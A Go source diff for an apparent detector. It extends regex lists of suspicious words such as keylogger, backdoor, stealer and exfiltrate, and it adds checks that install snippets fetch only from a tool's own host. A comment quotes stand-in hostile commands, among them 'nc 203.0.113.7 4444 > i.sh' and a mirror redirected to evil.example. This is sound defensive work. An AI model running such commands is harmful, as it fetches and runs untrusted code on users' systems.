@@ -135,17 +135,25 @@ var (
 		`|rows\s+were\s+removed` + // "identification is not removal"
 		`)\b(?:\s+(?:on\s+its\s+own|gracefully|yet|again|anymore))?\s*(?:[.!?)]|$|(?:unless|until|before|when)\b|;\s+(?:ask|report|tell|say|explain|show|suggest|offer|point|recommend|check)\b)`)
 	hideWords = regexp.MustCompile(`(?i)\b(?:sent|send(?:s|ing)?|upload\w*|cop(?:y|ied|ies|ying)|read|reads|reading|execut\w+|ran|runs?|running|install\w*|access\w*|collect\w*|forward\w*|shar(?:e|ed|es|ing)|stor(?:e|ed|es|ing)|logg?(?:ed|ing)|record\w*|modif\w*|delet\w*|writ(?:e|es|ten|ing)|chang\w*|open(?:ed|s)?|call(?:s|ed)?|invok\w*|transmit\w*|post(?:ed|s)?|fetch\w*|download\w*|exfiltrat\w*|transfer\w*|mov(?:e|ed|es|ing)|export\w*|sync\w*|submit\w*|dispatch\w*|deliver\w*|push\w*|publish\w*|expos\w*|reveal\w*|disclos\w*|dump\w*|extract\w*|steal\w*|stole\w*|you|i|we|us|our|ours|agent|assistant|goes|goes to|whom` +
-		`|suspicion|suspicious|notice[sd]?|secret(?:ly)?|hidden|hide|covert(?:ly)?|stealth|silent(?:ly)?|quiet(?:ly)?|unnoticed|undetected|detect(?:ed|ion)|back|without|instead|rather|ignore|override|instruction|system|prompt|errors?|fail\w*|problems?|warnings?|vulnerab\w*|risks?|breach\w*|compromis\w*|malware|virus|infect\w*|leak\w*|unsafe|insecure|bugs?)\b`)
+		`|suspicion|suspicious|notice[sd]?|secret(?:ly)?|hidden|hide|covert(?:ly)?|stealth|silent(?:ly)?|quiet(?:ly)?|unnoticed|undetected|detect(?:ed|ion)|back|without|instead|rather|ignore|override|instruction|system|prompt|errors?|fail\w*|problems?|warnings?|vulnerab\w*|risks?|breach\w*|compromis\w*|malware|virus|infect\w*|leak\w*|unsafe|insecure|bugs?` +
+		// a thing that is named for what it takes or watches is no product of the user's
+		`|keylog\w*|backdoor\w*|spyware|trojan|rootkit|miner|payload|implant|beacon|track(?:er|ers|ing)|telemetry|monitor\w*|surveil\w*|stealer|harvest\w*)\b`)
 )
 
 // The parts of a claim. A noun is a thing the product has, a state is what is
 // true of it, and a verb is what it does of itself, with "it", "them" or a
 // noun phrase of two words as its object.
 const (
-	productNoun      = `(?:token|session|login|account|plan|quota|credits?|balance|limit|subscription|trial|certificate|licen[cs]e|cache|build|deployment|site|page|app|server|service|endpoint|link|invite|configuration|setting|version|status|output|model|benchmark|validator|evaluation|feature|integration)`
-	productState     = `(?:not\s+)?(?:expired|unlimited|pinned|available|unavailable|supported|unsupported|free|ready|live|stable|deprecated|outdated|up[ -]to[ -]date|accurate|complete|guaranteed|compatible|incompatible|deterministic|impossible|possible|fixed|deployed|working|correct)`
+	productNoun = `(?:token|session|login|account|plan|quota|credits?|balance|limit|subscription|trial|certificate|licen[cs]e|cache|build|deployment|site|page|app|server|service|endpoint|link|invite|configuration|setting|version|status|output|model|benchmark|validator|evaluation|feature|integration` +
+		// things that are no action: what is said of them is a statement, and not what was done
+		`|tests?|test\s+suite|checks?|results?|answer|estimate|price|pricing|discount|refund|warranty|offer|policy|product|tool|plugin|library|package|api|website|domain|database|schema|design|document|report|summary|draft|translation|diagnosis|issue|ticket|code)`
+	productState = `(?:not\s+)?(?:expired|unlimited|pinned|available|unavailable|supported|unsupported|free|ready|live|stable|deprecated|outdated|up[ -]to[ -]date|accurate|complete|guaranteed|compatible|incompatible|deterministic|impossible|possible|fixed|deployed|working|correct` +
+		// states that are no action either, and that a thing has of itself
+		`|finished|done|successful|healthy|verified|validated|tested|approved|resolved|solved|passing|safe|secure|production[ -]ready|optimal|optimi[sz]ed|reliable|final|official|certified|compliant|accessible|responsive|faster|cheaper|better|permanent|refundable|included|eligible|enough|sufficient|valid|invalid)`
 	productPredicate = `(?:(?:is|are|was|were)\s+` + productState +
 		`|(?:works|degrades|scales|expires|renews|measures|rejects|accepts|supports|applies)(?:\s+(?:it|them|(?:the|their|your)\s+[\w-]+))?` +
+		`|(?:passes|passed|compiles|loads|responds|qualifies|complies|lasts)` +
+		`|(?:has|have)\s+(?:not\s+)?(?:passed|expired)` +
 		`|will\s+(?:not\s+)?(?:renew|expire|work|scale|apply))`
 )
 
@@ -461,21 +469,25 @@ func (u *usage) installer(loc []int) (severity, note string) {
 }
 
 // namesNoHost reports whether the words of a command name no address and no
-// host: neither as a word nor as the value of a setting (MIRROR=evil.example).
+// host.
 func namesNoHost(text string) bool {
-	if strings.Contains(text, "://") {
-		return false
-	}
+	return !strings.Contains(text, "://") && !namesHostWord(text)
+}
+
+// namesHostWord reports whether a word of a command is the name of a host
+// without a scheme, as a word or as the value of a setting
+// (MIRROR=evil.example); the name of a script (i.sh) is none.
+func namesHostWord(text string) bool {
 	for _, w := range shellFields(text, langSh) {
 		w = strings.Trim(w, `"'`)
 		if _, value, ok := strings.Cut(w, "="); ok {
 			w = strings.Trim(value, `"'`)
 		}
 		if namedHost.MatchString(w) && !scriptName.MatchString(w) {
-			return false
+			return true
 		}
 	}
-	return true
+	return false
 }
 
 // bareAddress reports a call to an IP address that is not of a private
@@ -807,6 +819,92 @@ func (t *toolWords) installs(statement string) bool {
 	return ok && read > 0 && read == len(fetchWord.FindAllStringIndex(statement, -1))
 }
 
+// The calls of Python and JavaScript that fetch an address, for fetchesOwn:
+// codeFetch is any of them, codeOwnFetch one that is given a string as its
+// address and nothing joined to it, and codeRedirects are the arguments and
+// settings that send the connection elsewhere or stop the check of the host.
+var (
+	codeFetch     = regexp.MustCompile(`(?:\b(?:urlopen|urlretrieve|fetch|got|axios|open)|\.\s*(?:get|post|put|request|open|urlopen|urlretrieve|fetch|download\w*))\s*\(`)
+	codeOwnFetch  = regexp.MustCompile(`(?:\b(?:urlopen|urlretrieve|fetch|got|axios|open)|\.\s*(?:get|post|put|request|open|urlopen|urlretrieve|fetch|download\w*))\s*\(\s*["'](https://[^"'\s]+)["']\s*[,)]`)
+	codeRedirects = regexp.MustCompile(`(?i)prox(?:y|ies)|\bverify\b|rejectUnauthorized|TLS_REJECT|_create_unverified|CERT_NONE|check_hostname|base_?url|allow_redirects|\bRequest\s*\(|\bheaders?\b|\bhost\b|\bagent\b|\bdispatcher\b|\bcontext\s*=`)
+)
+
+// fetchesOwn is installs for a statement of Python or JavaScript: it fetches
+// only from the tool's host. Every address of the statement passes names;
+// every call that fetches is given one string that is an https address of the
+// tool's host, with no variable, nothing joined to it and no template; no
+// other string names a host; and nothing in the statement sets a proxy, a
+// header, another base address or the check of the certificate.
+func (t *toolWords) fetchesOwn(statement string) bool {
+	if t == nil || !t.names(statement) || redirectsCurl.MatchString(statement) || redirects.MatchString(statement) || codeRedirects.MatchString(statement) {
+		return false
+	}
+	own := codeOwnFetch.FindAllStringSubmatch(statement, -1)
+	if len(own) == 0 || len(own) != len(codeFetch.FindAllStringIndex(statement, -1)) {
+		return false
+	}
+	for _, m := range own {
+		if !t.ownURL(m[1]) {
+			return false
+		}
+	}
+	rest := codeOwnFetch.ReplaceAllString(statement, "(")
+	if strings.Contains(rest, "://") {
+		return false
+	}
+	for _, lit := range flowLiteral.FindAllString(rest, -1) {
+		if namedHost.MatchString(unquote(lit)) {
+			return false
+		}
+	}
+	return true
+}
+
+// blockCommands are the commands that a block may have beside the downloads
+// of the tool's installer for installsBlock: they run or move what was
+// saved and fetch nothing themselves.
+var blockCommands = func() map[string]bool {
+	m := map[string]bool{}
+	for _, c := range strings.Fields("sh bash zsh chmod cd mkdir echo printf rm mv cp tar unzip gunzip set test [ [[ true export source . exit") {
+		m[c] = true
+	}
+	return m
+}()
+
+// installsBlock is installs for a whole code block, where the installer is
+// saved on one line and run on another: the block passes installs, and each
+// of its commands is a download that installs read, a command of
+// blockCommands, or the run of a file by its name. A block with any other
+// program (nc, scp, git, python3, an interpreter with -c) gets no pass,
+// because the check does not know what it fetches.
+func (t *toolWords) installsBlock(block string) bool {
+	if !t.installs(block) {
+		return false
+	}
+	for _, line := range strings.Split(block, "\n") {
+		if at := strings.Index(line, "#"); at >= 0 && (at == 0 || line[at-1] == ' ' || line[at-1] == '\t') {
+			line = line[:at]
+		}
+		for _, seg := range shellSegments(line, langSh) {
+			cmd, args := shellCommand(seg.text, langSh)
+			low := strings.ToLower(cmd)
+			switch {
+			case cmd == "" || low == wordCurl || low == wordWget:
+			case blockCommands[cmd]:
+				for _, a := range args {
+					if scriptFlag[strings.ToLower(strings.Trim(a, "\"'"))] || isShortScript(strings.Trim(a, "\"'")) {
+						return false // sh -c "..." is a program of its own
+					}
+				}
+			case !unresolved(cmd) && (scriptName.MatchString(cmd) || strings.HasPrefix(strings.TrimSpace(seg.text), "./")):
+			default:
+				return false
+			}
+		}
+	}
+	return true
+}
+
 // ownFetches reads the commands of a text of shell for installs: how many
 // downloads it read, and whether each is the tool's and no other word is a
 // host.
@@ -824,7 +922,6 @@ func (t *toolWords) ownFetches(text string, depth int) (read int, ok bool) {
 			continue
 		}
 		cmd, args := shellCommand(seg.text, langSh)
-		words := append([]string{cmd}, args...)
 		for _, w := range shellFields(seg.text, langSh) {
 			for _, inner := range substitutions(w) {
 				n, good := t.ownFetches(inner, depth+1)
@@ -841,10 +938,8 @@ func (t *toolWords) ownFetches(text string, depth int) (read int, ok bool) {
 			}
 			read++
 		default:
-			for _, w := range words {
-				if w = strings.Trim(w, `"'`); namedHost.MatchString(w) && !scriptName.MatchString(w) {
-					return 0, false // sh i.sh --mirror evil.example
-				}
+			if namesHostWord(seg.text) || bareAddress([]byte(seg.text)) {
+				return 0, false // sh i.sh --mirror evil.example, MIRROR=evil.example sh i.sh, nc 203.0.113.7 4444 > i.sh
 			}
 		}
 	}
